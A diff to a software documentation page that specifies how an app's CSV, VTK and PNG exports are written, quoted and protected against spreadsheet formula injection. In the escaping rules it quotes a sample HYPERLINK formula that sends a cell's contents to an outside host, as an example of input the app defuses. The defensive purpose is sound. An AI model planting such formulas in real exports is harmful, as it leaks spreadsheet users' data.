@@ -8,7 +8,7 @@ This page was drafted with spec 1C under `docs/specs/drafts/docs/` and committed
 
 - Every export file, CSV, VTK or PNG, from File > Export, the sweep window's Export CSV or headless `--export-dir`, is written through `writeExportFileAtomic` (`native/apps/cryostudio/export_write.hpp`): the bytes go to a temporary file in the destination's directory (`<name>.cryo-tmp-<pid>-<n>`), are flushed, and the temporary file is renamed over the final name. This is the write of the 1A atomic save (`writeProjectFileAtomic`). Files are written in binary: the bytes on disk are the bytes this page specifies.
 - A failed write leaves the destination as it was: an earlier file keeps its bytes, no partial file sits under the final name, and the temporary file is removed. The window reports the failure through its file-error message; the command line prints `<tool>: export write failed for '<path>': <reason>` and exits non-zero.
-- On Linux a new export file is created with mode 0600 (owner read and write), as a saved design is.
+- On Linux an export file the app creates or replaces gets mode 0600 (owner read and write), as a saved design does; the mode of a file it replaces is not kept.
 
 ## Rules for every CSV file
 
@@ -16,7 +16,7 @@ This page was drafted with spec 1C under `docs/specs/drafts/docs/` and committed
 - UTF-8 with a byte-order mark (EF BB BF). LF line endings, including after the last line. Comma separator, `.` decimal mark. No current writer turns the BOM off. The `bom` option exists for an external schema that cannot take one, such as the bench predicted CSV.
 - RFC 4180 quoting: a field is quoted only when it contains a comma, a double quote, CR or LF. An embedded quote is doubled.
 - Formula characters (step 1C.7). A text cell that starts with `=`, `+`, `-`, `@`, a tab or a carriage return is written with a single quote (`'`) in front, and the quoting rule above then applies to the result, so a spreadsheet shows the cell as text and never evaluates it. Example: the label `=HYPERLINK("http://x/?"&A1,"click")` is written `"'=HYPERLINK(""http://x/?""&A1,""click"")"`. This covers every text cell: labels and ids of sources and bodies, placement keys, warning codes and texts, headers built from a label (a transient series `<label>_C`, a run-record metric `Tj:<label>_K`), and the run-record and sweep cells (id, label, status, error, sweep id and field, warning codes). Numbers are never text cells: a value written by `csvNumber` or `csvInt` keeps its leading minus sign and gets no quote.
-- Stamp values are not quoted. Where a stamp value holds a comma, a spreadsheet splits the line there, so a piece after a comma that starts with `=`, `+`, `-`, `@` or a tab gets the same single quote. No stamp value the app writes today holds a comma unless a user-chosen id does (the loop `station` line).
+- Stamp values are not quoted. Where a stamp value holds a comma, a spreadsheet splits the line there, so a piece after a comma that starts with `=`, `+`, `-`, `@`, a tab or a double quote gets the same single quote. No stamp value the app writes today holds a comma unless a user-chosen id does (the loop `station` line).
 - Real numbers: `%.17g` of the value after unit conversion. Counts, ids, bins and iterations: `%lld`. Booleans: `true` or `false`.
 - A non-finite value or an absent optional value is an empty field.
 - Units: every GUI CSV uses screen units, named in each header or in the `unit` column. Headless SI dumps owned by other specs are not GUI exports.
@@ -26,7 +26,7 @@ This page was drafted with spec 1C under `docs/specs/drafts/docs/` and committed
 - Stamp lines start with `#` and have the form `# key: value`. Readers that need a plain table skip them (pandas: `comment='#'`). Excel opens the file by double-click only when the Windows list separator is a comma; otherwise use Data > From Text/CSV with comma and `.`.
 - Versioning: adding a column or a long-format row is additive and keeps `cryostudio-export-1`. Removing or renaming one bumps the format id.
 - Default file name: the table id with `_` replaced by `-`, then `-YYYY-MM-DD.csv` (local date). Headless `--export-dir <dir>` (the directory must exist; an existing file is replaced as "Rules for every file" says) writes `<table id>.csv` and `temperature_field.vtk`. The window's File > Export uses the same rule for the VTK: `temperature-field-YYYY-MM-DD.vtk`.
-- The save dialog. On Windows it is the system's save dialog, which asks before it replaces a file and adds the item's extension to a name typed without one. On Linux it is zenity with `--confirm-overwrite`, and the app adds the item's extension (`csv`, `vtk`, `png`) to a returned name whose last component has none.
+- The save dialog. On Windows it is the system's save dialog, which asks before it replaces a file and adds the item's extension to a name typed without one. On Linux it is zenity with `--confirm-overwrite`, and the app adds the item's extension (`csv`, `vtk`, `png`) to a returned name whose last component has none. zenity asked about an overwrite only for the name it returned, so when the extension was added and a file of the extended name exists, the app asks once more (`zenity --question`: "<name> already exists. Replace it?") and saves nothing on No or when the question is closed.
 
 ## Stamp block
 
